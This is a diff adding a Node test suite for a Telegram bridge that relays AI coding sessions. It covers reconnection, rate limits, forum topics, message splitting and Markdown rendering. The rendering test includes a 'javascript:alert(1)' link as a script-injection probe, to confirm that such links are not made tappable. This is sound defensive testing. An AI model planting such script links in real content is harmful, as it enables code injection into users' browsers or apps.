+    await x.last(/^Your computer was away when you wrote this/);
+    assert.ok(performance.now() - woke < 1500);
+    assert.deepEqual(s.messages(), []);
+  });
+
+  test("what was pressed while the computer slept is late, although it was asking for news all the time", async (t) => {
+    let behind = -10 * 60e3;
+    const x = await shared(t, { telegram: { skew: behind }, options: { now: () => Date.now() + behind }, ms: { beat: 10e3 } }), { tg, s } = x, a = s.asks({}), one = await asked(x);
+    await until(() => tg.waiting, "a request for news");
+    await sleep(30);
+    behind = tg.skew = 0;
+    assert.match((await alerts(tg.presses(ADA, one, "Allow once"))).text, /^Your computer was away when you chose this/);
+    await until(() => tg.waiting, "a request for news");
+    assert.equal(a.done, false);
+    tg.presses(ADA, one, "Allow once");
+    assert.deepEqual(await a.result, { how: "allowed" });
+  });
+
+  test("when this computer's clock is set, what comes after that is still on time", async (t) => {
+    for (const [from, beat] of [[-3 * HOUR, 10e3], [26 * HOUR, 10e3], [-3 * HOUR, 40]]) {
+      let off = from;
+      const x = await shared(t, { options: { now: () => Date.now() + off }, ms: { beat } }), { tg, s, topic } = x, a = s.asks({}), one = await asked(x);
+      await until(() => tg.waiting, "a request for news");
+      off = 0;
+      tg.says(ADA, "On time", { topic });
+      await until(() => s.messages().length, "the message");
+      await until(() => tg.waiting, "a request for news");
+      tg.presses(ADA, one, "Allow once");
+      assert.deepEqual(await a.result, { how: "allowed" });
+    }
+  });
+
+  // ---- the connection
+
+  test("one lost request is nothing, and through a longer break it says so and goes on trying", async (t) => {
+    const x = await shared(t), { tg, s, said, lines } = x;
+    tg.fault("getUpdates", "cut");
+    tg.says(EVE, "wakes it up");
+    await tg.wait(EVE, /only talks/);
+    assert.deepEqual(said, ["connecting", "on"]);
+    tg.down = true;
+    tg.server.closeAllConnections();
+    await until(() => said.length === 3, "the word that it's gone");
+    assert.deepEqual([said[2], x.chat.status().text], ["connecting Telegram can't be reached. Trying again.", "Telegram can't be reached. Trying again."]);
+    s.says("Still **there**.");
+    s.done();
+    await sleep(150);
+    tg.down = false;
+    await x.last(/Still there/);
+    assert.deepEqual([said.at(-1), lines.filter((l) => /not connected/.test(l)).length], ["on", 1]);
+    for (const [status, description] of [[500, "Internal Server Error: restart"], [502, "Bad Gateway"]]) tg.fault("getUpdates", [status, description], 2);
+    tg.server.closeAllConnections();
+    await until(() => said.at(-1) === "connecting Telegram turned the connection down. Trying again.", "the word for that");
+    await until(() => said.at(-1) === "on", "it to go on");
+  });
+
+  test("the pauses between two tries grow, and are as long as Telegram wants", async (t) => {
+    const x = await setUp(t, { ms: { again: 20, longest: 100 } }), { tg } = x, tries = () => tg.calls.filter((c) => c.method === "getMe").map((c) => c.at);
+    tg.fault("getMe", [500, "Internal Server Error"], 6);
+    x.chat.pair();
+    await x.on();
+    const gaps = tries().slice(1).map((at, i) => at - tries()[i]);
+    assert.ok(gaps.length === 6 && gaps[0] < 45 && gaps[2] > 35 && gaps[5] > 45 && gaps[5] < 160, gaps.map(Math.round).join());
+    tg.slowDown("getUpdates", 10); // of its seconds: 200 ms
+    tg.server.closeAllConnections();
+    const n = tg.calls.length;
+    await until(() => tg.calls.slice(n).some((c) => c.how === 429), "the refusal");
+    const at = tg.calls.findLast((c) => c.how === 429).at;
+    await until(() => tg.calls.at(-1).at > at, "the next try");
+    assert.ok(tg.calls.find((c) => c.at > at).at - at >= 195);
+  });
+
+  test("in another network, it connects again at once", async (t) => {
+    let where = "home";
+    const x = await shared(t, { options: { nets: () => where } }), { tg, said } = x;
+    await until(() => tg.waiting, "a request for news");
+    const n = tg.count("getMe");
+    where = "train";
+    tg.me.first_name = "Another name";
+    await until(() => tg.count("getMe") > n, "a new connection");
+    await until(() => tg.waiting, "a request for news");
+    assert.deepEqual(said, ["connecting", "on"], "which nobody has to hear about");
+    assert.equal(x.chat.status().bot, "Another name");
+  });
+
+  test("a request that nobody answers is given up", async (t) => {
+    const x = await shared(t, { ms: { call: 150 } }), { tg, s } = x;
+    tg.fault("sendMessage", "silent");
+    s.says("Here.");
+    s.done();
+    await until(() => x.lines.some((l) => /couldn't post \(TIMEOUT\)/.test(l)), "the word");
+    assert.equal(tg.count("sendMessage"), 2, "it isn't repeated by the module: it may be there");
+  });
+
+  test("when its token isn't accepted any more it says what to do, and stops for good", async (t) => {
+    const x = await shared(t), { tg, said, chat } = x;
+    tg.fault("getUpdates", [401, "Unauthorized"], 2);
+    tg.server.closeAllConnections();
+    await until(() => said.at(-1) === "on" && said.length > 2, "it to go on after a short refusal");
+    tg.token = "12345:another-token-that-is-not-a-real-one";
+    tg.server.closeAllConnections();
+    await until(() => chat.state === "refused", "the refusal");
+    assert.match(said.at(-1), /^refused Telegram doesn't accept the bot's token any more: it was replaced, or the bot was deleted\. Set it up again: .*slash-rc(?:\.mjs)? telegram setup, in a terminal\.$/);
+    assert.equal(x.service.life, null);
+    const n = tg.calls.length;
+    await sleep(120);
+    assert.equal(tg.calls.length, n);
+    tg.token = TOKEN;
+    await x.session("borea");
+    assert.equal(chat.state, "on", "sharing a session is worth another try");
+  });
+
+  test("of two computers with one bot, the newer one keeps it and the other says what to do", async (t) => {
+    const x = await shared(t), { tg } = x, y = await setUp(t, { tg });
+    await until(() => x.chat.state === "on" && tg.waiting, "the first");
+    y.chat.pair();
+    await until(() => x.chat.state === "refused", "one of them to let go");
+    assert.match(x.said.at(-1), /^refused Another computer or program uses this bot, and Telegram tells only one of them what you write\. Each computer needs a bot of its own: .* telegram setup, in a terminal\.$/);
+    await until(() => y.chat.state === "on", "the other one");
+    const n = tg.count("getMe");
+    await sleep(150);
+    assert.deepEqual([tg.count("getMe"), y.chat.state], [n, "on"], "and that's the end of it");
+  });
+
+  test("a single conflict passes, and a bot that reports to an address on the web is left alone", async (t) => {
+    const x = await shared(t), { tg, said } = x, conflict = [409, "Conflict: terminated by other getUpdates request; make sure that only one bot instance is running"];
+    tg.fault("getUpdates", conflict, 2);
+    tg.server.closeAllConnections();
+    await until(() => said.includes("connecting Another computer or program uses this bot as well. Trying again."), "the word for that");
+    await until(() => said.at(-1) === "on", "it to go on");
+    tg.webhook = "https://bot.example.org/hook";
+    tg.server.closeAllConnections();
+    await until(() => x.chat.state === "refused", "the refusal");
+    assert.match(said.at(-1), /^refused Another program uses this bot: Telegram sends what comes in to an address on the web\. Each computer needs a bot of its own: /);
+    assert.equal(tg.webhook, "https://bot.example.org/hook");
+  });
+
+  test("it stops and starts as often as it is told to, and leaves nothing running", async (t) => {
+    const x = await shared(t), { tg, s, service } = x;
+    for (let i = 0; i < 5; i++) { service.start(); service.start(); service.stop(); service.stop(); }
+    service.start();
+    await until(() => tg.waiting, "a request for news");
+    s.works();
+    await until(() => tg.draft(ADA, s.topic()), "the line about what it does");
+    service.stop();
+    await until(() => !tg.waiting, "the request to end");
+    const n = tg.calls.length;
+    await sleep(120);
+    assert.deepEqual([tg.calls.length, service.telegram.open.size, service.jobs.size, service.doing.size], [n, 0, 0, 0]);
+    await assert.rejects(service.post(s.ref(), { kind: "text", from: "note", text: "hi" }), { code: "STOPPED" });
+  });
+
+  // ---- topics
+
+  test("a topic that somebody deleted is started again", async (t) => {
+    const x = await shared(t), { tg, s, topic } = x;
+    tg.deletes(ADA, topic);
+    s.says("Hello again.");
+    s.done();
+    await until(() => s.ref() && s.topic() !== topic, "another topic");
+    const said = await tg.wait(ADA, /Hello again/);
+    assert.equal(said.message_thread_id, s.topic());
+    tg.says(ADA, "Fine", { topic: s.topic() });
+    await until(() => s.messages().length, "a message from there");
+    tg.says(ADA, "Hm", { topic }); // from an app that hasn't heard
+    await sleep(60);
+    assert.deepEqual(s.messages(), ["Fine"]);
+  });
+
+  test("when topics are switched off for the bot it goes on without, and with them when they are back", async (t) => {
+    const x = await shared(t), { tg, s, topic } = x;
+    tg.me.has_topics_enabled = false;
+    s.says("Without a topic.");
+    s.done();
+    const one = await tg.wait(ADA, /Without a topic/, 0);
+    assert.equal(look(one), "*atlas*\nWithout a `topic.`".replace("`topic.`", "topic."));
+    assert.equal(x.service.threads, false);
+    assert.equal(tg.count("setMySettings"), 0, "that is up to them");
+    tg.says(ADA, "I see", { to: one });
+    await until(() => s.messages().length, "their answer to that");
+    tg.me.has_topics_enabled = true;
+    x.service.hurry(x.service.life);
+    await until(() => x.service.threads, "it to notice");
+    s.says("With one again.");
+    s.done();
+    const two = await tg.wait(ADA, /With one again/);
+    assert.ok(two.message_thread_id && two.message_thread_id !== topic);
+  });
+
+  test("where there are no topics, the message that is answered says which session is meant", async (t) => {
+    const x = await setUp(t, { telegram: { topics: false } }), { tg } = x, one = await x.session();
+    assert.equal(look(one.head()), "*atlas*\nExample Tool in `/work/atlas`\n*Ready*\n\nReply to one of its messages to write to it.");
+    tg.says(ADA, "There is only one");
+    await until(() => one.messages().length, "a message without a doubt");
+    const two = await x.session("borea");
+    tg.says(ADA, "Which one?");
+    await tg.wait(ADA, /^More than one session is shared, so it isn't clear which one you mean\. Reply to one of its messages\.$/);
+    tg.says(ADA, "You", { to: two.head() });
+    await until(() => two.messages().length, "a message to the second");
+    two.typed("Hello");
+    two.says("Hi.");
+    two.done();
+    assert.equal(look(await tg.wait(ADA, /Hi\./)), "*borea*\nHi.");
+    assert.equal(look(tg.find(ADA, /Hello/)), "*borea*\n*Typed at the computer*\n»Hello«");
+    one.works();
+    await until(() => /Working/.test(one.head().text), "the first message to say it");
+    tg.says(ADA, "And you", { to: tg.find(ADA, /Hi\./) });
+    await until(() => two.messages().length === 2, "a message to the second, again");
+    const a = one.question(colour, checks), form = await tg.wait(ADA, /2 questions/);
+    assert.match(look(form), /Or reply to this message with an answer of your own\./);
+    tg.says(ADA, "Green", { to: form });
+    await until(() => /Question 2/.test(form.text), "the next question");
+    tg.presses(ADA, form, "☐ Lint");
+    await until(() => buttons(form)[1] === "☑ Lint", "the tick");
+    tg.presses(ADA, form, "Back | Next".split(" | ")[1]);
+    await until(() => buttons(form)[0] === "Send answers", "the end");
+    tg.presses(ADA, form, "Send answers");
+    assert.deepEqual((await a.result).answers, { "Which colour?": "Green", "What to check?": "Lint" });
+    assert.deepEqual([one.messages(), two.messages(), tg.count("createForumTopic"), tg.count("sendMessageDraft")], [["There is only one"], ["You", "And you"], 0, 0]);
+  });
+
+  test("a topic that was made, but nobody heard so, is the one that is used", async (t) => {
+    const x = await setUp(t), { tg } = x;
+    tg.fault("createForumTopic", "lost");
+    const one = x.session();
+    await until(() => x.lines.some((l) => /couldn't post/.test(l)), "the loss");
+    const other = x.session("atlas2", { title: "atlas" }); // at the same time, and with the same name
+    x.again();
+    const topics = [(await one).topic(), (await other).topic()];
+    assert.deepEqual([[...tg.chats.get(ADA.id).topics.keys()].sort(), x.service.spare.size], [topics.sort(), 0], "two sessions, and two topics");
+    // One that was made long ago isn't: it may be a session's that is over.
+    const m = { message_id: 90, from: BOT, chat: { id: ADA.id, type: "private" }, date: Math.floor(tg.now() / 1000) - 7200, message_thread_id: 90, is_topic_message: true };
+    tg.news("message", { ...m, forum_topic_created: { name: "borea", icon_color: 16766590 } });
+    await until(() => tg.waiting && !tg.queue.length, "it to be taken");
+    await x.session("borea");
+    assert.equal(x.lines.length, 1);
+  });
+
+  // ---- what the session is doing
+
+  test("while it works Telegram says so, with a Stop button", async (t) => {
+    const x = await shared(t), { tg, s, topic } = x, doing = () => tg.draft(ADA, topic);
+    s.works();
+    await until(() => doing()?.text === "Working", "the line");
+    assert.equal(doing().can_stop, true);
+    s.tool();
+    s.tool();
+    await until(() => doing()?.text === "Working, 2 steps so far", "the steps");
+    await sleep(FAST.keep + 200);
+    assert.ok(doing(), "Telegram takes it away after half a minute, so it is shown again");
+    tg.stops(ADA, topic);
+    await until(() => s.got.some((m) => m.t === "stop"), "the stop");
+    await x.last(/^(?:Stopping\.|Example stops before its next step\.)$/);
+    await until(() => doing(), "the line, which that message took away");
+    s.says("Stopped it.");
+    s.done();
+    await x.last(/Stopped it/);
+    const n = tg.count("sendMessageDraft");
+    await sleep(FAST.keep + 100);
+    assert.deepEqual([doing(), tg.count("sendMessageDraft")], [null, n], "and then no more");
+    tg.says(ADA, "/stop@slash_rc_example_bot", { topic });
+    await x.last(/^Example isn't working right now\.$/);
+  });
+
+  test("a message takes that line away, so it's shown again after each", async (t) => {
+    const x = await shared(t, { ms: { keep: 20e3 } }), { tg, s, topic } = x;
+    s.works();
+    for (const n of [1, 2]) {
+      await until(() => tg.draft(ADA, topic), "the line");
+      s.typed(`Number ${n}`);
+      await x.last(new RegExp(`Number ${n}`));
+      assert.equal(tg.draft(ADA, topic), null);
+    }
+    await until(() => tg.draft(ADA, topic), "the line");
+  });
+
+  for (const [status, description] of [[400, "Bad Request: method is not available"], [429, "Too Many Requests: retry after 100"]]) {
+    test(`where that can't be shown (${status}), everything else goes on`, async (t) => {
+      const x = await shared(t), { tg, s } = x;
+      tg.fault("sendMessageDraft", [status, description, status === 429 ? { parameters: { retry_after: 3 } } : {}], 9);
+      s.works();
+      await until(() => tg.count("sendMessageDraft"), "a try");
+      s.tool();
+      s.says("Done.");
+      s.done();
+      await x.last(/Done/);
+      s.works();
+      s.tool();
+      await until(() => /Working/.test(s.head().text), "the first message to say it instead");
+      await sleep(80);
+      assert.equal(tg.count("sendMessageDraft"), 1, "it isn't tried again for a while");
+    });
+  }
+
+  test("the first message says what the session is doing, and in the end that it is over", async (t) => {
+    const x = await shared(t), { tg, core, s, topic } = x, head = s.head(), state = (what) => until(() => what.test(look(head)), `${what}, not ${look(head)}`);
+    s.works();
+    await state(/\*Working\*/);
+    const a = s.asks({});
+    await state(/\*Needs you\*/);
+    tg.presses(ADA, await asked(x), "Answer at the computer");
+    assert.equal(await a.result, null);
+    await state(/\*Asking at the computer\*/);
+    core.update?.(s.s, { title: "atlas, part 2" });
+    s.s.title = "atlas, part 2";
+    core.changed?.(s.s);
+    s.done();
+    await state(/\*Ready\*/);
+    const edits = head.edits;
+    core.turnOff("atlas");
+    await until(() => !x.chat.threads.size, "the thread to close");
+    assert.match(look(head), /^\*atlas.*\*\nExample Tool in `\/work\/atlas`\n\*Not shared any more\*: .+\.\n\nWhat you write here goes nowhere now\. `\/delete` removes this thread\.$/);
+    await until(() => /^Ended: atlas/.test(tg.chats.get(ADA.id).topics.get(topic).name), "the topic's name");
+    assert.ok(head.edits <= edits + 2);
+    tg.says(ADA, "Hello?", { topic });
+    await tg.wait(ADA, /^No session is shared here right now\. \/slash-rc telegram in a session on your computer does that\.$/, topic);
+  });
+
+  test("a thread can be deleted when its session is over", async (t) => {
+    const x = await shared(t), { tg, core, s, topic } = x, topics = tg.chats.get(ADA.id).topics, other = await x.session("borea");
+    tg.says(ADA, "/delete", { topic });
+    await x.last(/^This session is still shared\. Its thread can be deleted once it isn't\.$/);
+    tg.says(ADA, "/delete");
+    await tg.wait(ADA, /^Send that in the thread that is to go\.$/, 0);
+    core.turnOff("atlas");
+    await until(() => /^Ended/.test(topics.get(topic).name), "the end");
+    tg.says(EVE, "/delete");
+    await tg.wait(EVE, /only talks/);
+    assert.ok(topics.has(topic));
+    tg.fault("deleteForumTopic", [500, "Internal Server Error"]);
+    tg.says(ADA, "/delete@slash_rc_example_bot", { topic });
+    await until(() => !topics.has(topic), "it to go");
+    tg.says(ADA, "/delete", { topic }); // it's gone already
+    await sleep(60);
+    assert.deepEqual([[...topics.keys()], s.messages(), other.messages(), x.lines.filter((l) => /couldn't/.test(l))], [[other.topic()], [], [], []]);
+  });
+
+  test("when a session ends, what nobody took is named first, and then the thread is closed", async (t) => {
+    const x = await shared(t), { tg, core, s, topic } = x;
+    s.works();
+    const a = s.asks({}), one = await asked(x);
+    s.s.driver.link = null; // nobody is there to take it
+    tg.says(ADA, "Look at main.rs, too", { topic });
+    await sleep(60);
+    core.turnOff("atlas");
+    await until(() => !x.chat.threads.size && /Not shared any more/.test(look(s.head())), "the thread to close");
+    await until(() => !one.reply_markup, "the prompt to close");
+    assert.equal(look(one), "*A request*\n*Remote control was turned off*");
+    assert.equal(a.done, true);
+  });
+
+  test("a message that is gone can't be changed, and that is no trouble", async (t) => {
+    const x = await shared(t), { tg, s, topic, lines } = x, a = s.asks({}), one = await asked(x);
+    tg.chats.get(ADA.id).messages.delete(one.message_id);
+    tg.presses(ADA, one, "Allow once");
+    assert.deepEqual(await a.result, { how: "allowed" });
+    s.says("Went well.");
+    s.done();
+    await x.last(/Went well/);
+    await until(() => lines.includes("telegram: a message that was to be changed isn't there any more"), "the word for that");
+    assert.ok(!lines.some((l) => /couldn't/.test(l)));
+    assert.equal(s.topic(), topic);
+  });
+
+  // ---- limits
+
+  test("it waits for as long as Telegram tells it to, and nothing is lost", async (t) => {
+    const x = await shared(t), { tg, s } = x;
+    tg.slowDown("sendMessage", 15); // of its seconds: 300 ms
+    s.works();
+    s.typed("One");
+    await until(() => tg.calls.some((c) => c.how === 429), "the word to wait");
+    x.service.edit(s.ref(), s.ref(), { kind: "session", title: "atlas", tool: "Example Tool", state: "Working" }); // whatever else there is waits, too
+    tg.says(ADA, null, { topic: x.topic, sticker: {} });
+    s.says("Two");
+    s.done();
+    await x.last(/Two/);
+    const sent = tg.calls.filter((c) => c.method === "sendMessage"), at = sent.findIndex((c) => c.how === 429);
+    assert.ok(sent[at + 1].at - sent[at].at >= 295, "nothing is sent before");
+    assert.deepEqual(x.seen().sort(), ["*Typed at the computer*\n»One«", "Only text can be passed on.", "Two"]);
+    // An answer to a person is tried again by the module, because the bridge doesn't.
+    tg.slowDown("sendMessage", 1, 2);
+    tg.says(ADA, "/delete", { topic: x.topic });
+    await x.last(/^This session is still shared/);
+  });
+
+  test("when several things wait for their turn, what a person is waiting for goes first", async (t) => {
+    const x = await setUp(t, { ms: { pace: 70 } }), { tg, service } = x, s = await x.session(), ref = s.ref();
+    await sleep(300);
+    const before = tg.all(ADA).length, card = (text) => ({ kind: "text", from: "note", text });
+    const ask = { kind: "ask", id: "aaaaaaaaaaaa", title: "Allow it?", about: [], blocks: [], more: [], flags: [], rule: "", buttons: [] };
+    const all = [1, 2, 3, 4, 5].map((n) => service.post(ref, card(`text ${n}`)));
+    service.edit(ref, ref, { kind: "session", title: "atlas", tool: "Example Tool", state: "Working" });
+    all.push(service.post(ref, ask), service.reply(ADA.id, s.topic(), "an answer"));
+    await Promise.all(all);
+    await until(() => /Working/.test(s.head().text), "the first message to be changed");
+    const got = tg.all(ADA).slice(before).map((m) => m.text);
+    assert.deepEqual([...got.splice(0, 3).sort(), ...got], ["text 1", "text 2", "text 3", "an answer", "Allow it?", "text 4", "text 5"], "three at once, which can pass each other on the way, and then one after the other");
+    assert.ok(tg.calls.findLastIndex((c) => c.method === "editMessageText") > tg.calls.findLastIndex((c) => c.method === "sendMessage"));
+  });
+
+  test("what isn't urgent doesn't use up what may be sent at once", async (t) => {
+    const x = await setUp(t, { ms: { pace: 300 } }), { tg, service } = x, all = [await x.session(), await x.session("borea")];
+    await sleep(1000);
+    const n = tg.calls.filter((c) => /^(send|edit)/.test(c.method)).length;
+    for (const s of all) service.edit(s.ref(), s.ref(), { kind: "session", title: "Another", tool: "Example Tool", state: "Working" });
+    await sleep(20);
+    await service.post(all[0].ref(), { kind: "text", from: "note", text: "now" });
+    assert.deepEqual(tg.calls.filter((c) => /^(send|edit)/.test(c.method)).slice(n).map((c) => c.method), ["editMessageText", "sendMessage"]);
+  });
+
+  test("of two changes to a message, the later one stays", async (t) => {
+    const x = await shared(t), { tg, s, service } = x, card = (state) => ({ kind: "session", title: "atlas", tool: "Example Tool", state });
+    await until(() => tg.waiting, "a request for news");
+    tg.fault("editMessageText", "late");
+    const n = tg.count("editMessageText");
+    service.edit(s.ref(), s.ref(), card("Working"));
+    await until(() => tg.count("editMessageText") > n, "the first change to be on its way");
+    service.edit(s.ref(), s.ref(), card("Needs you"));
+    await until(() => /Needs you/.test(s.head().text), "the second");
+    // And nothing that was still to be changed comes after the last word.
+    tg.fault("editMessageText", "late");
+    service.edit(s.ref(), s.ref(), card("Ready"));
+    await until(() => tg.count("editMessageText") === n + 3, "the third change to be on its way");
+    service.edit(s.ref(), s.ref(), card("Working"));
+    await service.edit(s.ref(), s.ref(), { ...card("Not shared any more"), over: "gone" });
+    await sleep(100);
+    assert.match(s.head().text, /Not shared any more/);
+  });
+
+  test("a button is let go in time, whatever becomes of the press, and what doesn't fit there goes into the chat", async (t) => {
+    const x = await shared(t), { tg, s, service } = x, story = "A long story. ".repeat(20).trim();
+    s.asks({});
+    const one = await asked(x);
+    service.on = { ...service.on, press: (e) => e.reply(story) };
+    await answered(tg.presses(ADA, one, "Deny"));
+    await x.last(/^A long story/);
+    service.on = { ...service.on, press: () => new Promise(() => {}) };
+    await answered(tg.presses(ADA, one, "Deny"));
+    service.on = { ...service.on, press: () => { throw new Error("no"); } };
+    tg.presses(ADA, one, "Deny");
+    await until(() => x.lines.includes("telegram: couldn't take in what came (Error)"), "the word that something went wrong");
+    tg.says(ADA, null, { topic: x.topic, voice: {} });
+    await x.last(/^Only text/);
+  });
+
+  test("a message that Telegram won't have is replaced by a line, and doesn't hold up the rest", async (t) => {
+    const x = await shared(t), { tg, s } = x;
+    tg.fault("sendMessage", [400, "Bad Request: ENTITIES_TOO_LONG"]);
+    s.typed("Fine");
+    s.says("Here it is.");
+    s.done();
+    await x.last(/Here it is/);
+    assert.deepEqual([x.seen(), x.lines.filter((l) => /turned down/.test(l))], [["Something can't be shown here. It's in slash-rc on your phone and at the computer.", "Here it is."], ["telegram: a message was turned down (BAD_ENTITIES)"]]);
+    tg.fault("sendMessage", [400, "Bad Request: BUTTON_DATA_INVALID"]);
+    s.asks({});
+    await x.last(/^Example needs you, for something that can't be shown here\./);
+    // Nobody can fill in a form that they don't see.
+    tg.fault("sendMessage", [400, "Bad Request: BUTTON_DATA_INVALID"]);
+    s.question(colour, checks);
+    await until(() => x.seen().filter((m) => /^Example needs you/.test(m)).length === 2, "the second line");
+    tg.says(ADA, "What is it?", { topic: x.topic });
+    await until(() => s.messages().length, "the message");
+  });
+
+  test("a bot that was blocked, or whose chat is gone, goes on once it isn't any more", async (t) => {
+    const x = await shared(t), { tg, s } = x, chat = tg.chats.get(ADA.id), says = async (text, code) => {
+      s.says(text);
+      s.done();
+      await until(() => x.lines.some((l) => l.includes(`couldn't post (${code})`)), "the word");
+    };
+    chat.blocked = true;
+    await says("Are you there?", "BLOCKED");
+    chat.blocked = false;
+    x.again();
+    await x.last(/Are you there/);
+    tg.chats.delete(ADA.id);
+    await says("And now?", "NO_CHAT");
+    tg.chats.set(ADA.id, chat);
+    x.again();
+    await x.last(/And now/);
+    assert.deepEqual([s.topic(), x.seen()], [x.topic, ["Are you there?", "And now?"]]);
+  });
+
+  // ---- words, both ways
+
+  test("a long answer comes in pieces that make one sound, and no address in it is fetched", async (t) => {
+    const x = await shared(t), { tg, s, topic } = x, text = Array.from({ length: 300 }, (_, i) => `Line ${i} of [a list](https://docs.example.org/${i}) with \`code\`.`).join("\n\n");
+    s.says(text);
+    s.done();
+    await x.last(/Line 299/);
+    const all = tg.bots(ADA, topic).slice(1);
+    assert.ok(all.length > 4 && all.every((m) => m.text.length <= 4096 && m.entities.length <= 100));
+    assert.deepEqual(all.map((m) => m.silent), [false, ...all.slice(1).map(() => true)]);
+    assert.equal(all.map((m) => m.text).join("\n").match(/Line \d+/g).length, 300);
+  });
+
+  test("what somebody writes arrives as they wrote it", async (t) => {
+    const x = await shared(t), { tg, s, topic } = x, says = async (text, more) => { const n = s.messages().length; tg.says(ADA, text, { topic, ...more }); await until(() => s.messages().length > n, text); return s.messages().at(-1); };
+    assert.equal(await says("  *as* `is` <b> &amp; 👩‍💻\n\t/compact "), "*as* `is` <b> &amp; 👩‍💻\n\t/compact");
+    assert.equal(await says("See this and example.org", { entities: [{ type: "text_link", offset: 4, length: 4, url: "https://example.org/a?b=c" }, { type: "bold", offset: 0, length: 3 }, { type: "url", offset: 13, length: 11 }] }), "See this (https://example.org/a?b=c) and example.org");
+    assert.equal(await says("Why?", { quote: { text: "All 12\npass", position: 0, is_manual: true } }), "> All 12\n> pass\n\nWhy?");
+    assert.equal(await says("Why?", { quote: { text: "All 12", position: 0 } }), "Why?");
+    assert.equal(await says("Look", { forward_origin: { type: "user", sender_user: EVE, date: 1 } }), "Look");
+    const rich = { blocks: [
+      { type: "heading", size: 2, text: "Plan" }, { type: "paragraph", text: ["Fix ", { type: "bold", text: "all" }, " in ", { type: "code", text: "a.sh" }, ", see ", { type: "url", text: "this", url: "https://example.org/x" }, " ", { type: "custom_emoji", custom_emoji_id: "1", alternative_text: "🙂" }] },
+      { type: "list", items: [{ label: "1.", blocks: [{ type: "paragraph", text: "one" }] }, { label: "2.", has_checkbox: true, is_checked: true, blocks: [{ type: "paragraph", text: "two\nlines" }] }] },
+      { type: "pre", language: "js", text: "let a;" }, { type: "divider" }, { type: "blockquote", blocks: [{ type: "paragraph", text: "said" }] },
+      { type: "table", cells: [[{ text: "a" }, { text: "b" }], [{ text: "1" }, {}]] }, { type: "details", summary: "More", blocks: [{ type: "mathematical_expression", expression: "x^2" }] }, { type: "anchor", name: "a" }, { type: "pullquote", text: "so" }, { type: "footer", text: "end" },
+    ] };
+    assert.equal(await says(null, { rich_message: rich }), "## Plan\n\nFix all in `a.sh`, see this (https://example.org/x) 🙂\n\n1. one\n2. [x] two\n   lines\n\n```js\nlet a;\n```\n\n---\n\n> said\n\n| a | b |\n| 1 |  |\n\nMore\n\nx^2\n\n> so\n\nend");
+
+    // What isn't only text isn't passed on, and that is said once.
+    const n = s.messages().length, told = () => tg.bots(ADA, topic).filter((m) => m.text === "Only text can be passed on.").length;
+    for (const more of [{ photo: [], caption: "look at this" }, { rich_message: { blocks: [{ type: "photo", photo: [] }, { type: "paragraph", text: "this" }] } }, { voice: {} }]) tg.says(ADA, null, { topic, ...more });
+    tg.says(ADA, "from another bot", { topic, via_bot: { id: 9, is_bot: true, first_name: "Other" } });
+    for (const i of [1, 2, 3]) tg.says(ADA, null, { topic, document: {}, media_group_id: "77", ...(i === 1 ? { caption: "three" } : {}) });
+    await until(() => told() === 5, "five answers");
+    await sleep(60);
+    assert.deepEqual([told(), s.messages().length], [5, n]);
+  });
+
+  test("a session that changes its name changes its topic's", async (t) => {
+    const x = await setUp(t), { tg, service } = x, s = await x.session(), ref = s.ref(), name = () => tg.chats.get(ADA.id).topics.get(s.topic()).name;
+    const card = { kind: "session", title: `A new\nname ${"x".repeat(200)}`, tool: "Example Tool", folder: "/work", state: "Ready" };
+    await service.edit(ref, ref, card);
+    await until(() => name() !== "atlas", "the name");
+    assert.deepEqual([name(), name().length], [`A new name ${"x".repeat(116)}…`, 128]);
+    const n = tg.count("editForumTopic");
+    await service.edit(ref, ref, { ...card, state: "Working" });
+    await until(() => /Working/.test(s.head().text), "the state");
+    assert.equal(tg.count("editForumTopic"), n);
+  });
+
+  test("after a restart it goes on in the same topics, with the same people", async (t) => {
+    const x = await shared(t), { tg, s, dir, topic } = x;
+    s.says("Before.");
+    s.done();
+    await x.last(/Before/);
+    x.chat.stop();
+    const y = await setUp(t, { tg, dir }), again = await y.session();
+    again.says("After.");
+    again.done();
+    await tg.wait(ADA, /After/, topic);
+    tg.says(ADA, "Good", { topic });
+    await until(() => again.messages().length, "the message");
+    assert.deepEqual([again.topic(), tg.chats.get(ADA.id).topics.size, y.store.data.people.length], [topic, 1, 1]);
+    // A session that ended while the daemon wasn't running is said to be over.
+    y.chat.stop();
+    const z = await setUp(t, { tg, dir });
+    await z.session("borea");
+    await until(() => tg.bots(ADA, topic).some((m) => /Not shared any more/.test(m.text)), "the word that it's over");
+  });
+});
+
+// ---- drawing
+
+const shown = (text, from = "tool") => {
+  const m = draw({ kind: "text", from, text, title: "atlas" }), tg = new FakeTelegram(), got = tg.text(m.text, m.entities);
+  assert.equal(got.text, m.text.trimEnd(), "it arrives as it was sent");
+  return got;
+};
+
+test("Markdown becomes what Telegram can show, and only links can be tapped on", () => {
+  const all = [
+    ["# Title\n\ntext **b** _i_ ~~s~~ `c`", "*Title*\ntext *b* _i_ ~s~ `c`"],
+    ["one\ntwo  \nthree\n\nfour", "one two\nthree\n\nfour"],
+    ["- a\n- b\n  - c\n\n3. x\n4. y", "• a\n• b\n    • c\n\n3. x\n4. y"],
+    ["- [ ] open\n- [x] done", "• ☐ open\n• ☑ done"],
+    ["**bold `code` bold**", "*bold *`code`* bold*"],
+    ["***both*** and **a _b_ c**", "*_both_* and *a _b_ c*"],
+    ["> quoted\n> > twice `x`\n\nafter", "»quoted\ntwice `x`«\nafter"],
+    ["```js\nlet a = 1;\n\n\tb();\n```\nthen", "```js|let a = 1;\n\n    b();|```\nthen"],
+    ["before\n\n---\n\nafter", "before\n\n———\n\nafter"],
+    ["| a | b |\n|---|--:|\n| 1 | 22 |\n| x |  |", "```|a   b\n─  ──\n1  22\nx|```"],
+    ["| Name | What it is for |\n|---|---|\n| `a.sh` | It starts everything there is, one after the other |", "`a.sh`\nWhat it is for: It starts everything there is, one after the other"],
+    ["[the docs](https://docs.example.org/a) https://example.org/b?c=1.", "[the docs](https://docs.example.org/a) https://example.org/b?c=1."],
+    ["[a](./b.md) [b](javascript:alert(1)) [c](tg://resolve?domain=x) [d](https://t.me/some_bot?start=1)", "a b c d (`https://t.me/some_bot?start=1`)".replace(/`/g, "")],
+    ["![a chart](https://example.org/c.png)", "[a chart](https://example.org/c.png)"],
+    ["<b>no</b> &lt;i&gt; &amp;amp; \\*", "<b>no</b> <i> &amp; *"],
+    ["Run /compact, ask @someone about #tag in README.md (or main.rs), node.js or a.json.", "Run `/compact`, ask `@someone` about `#tag` in `README.md` (or `main.rs`), node.js or a.json."],
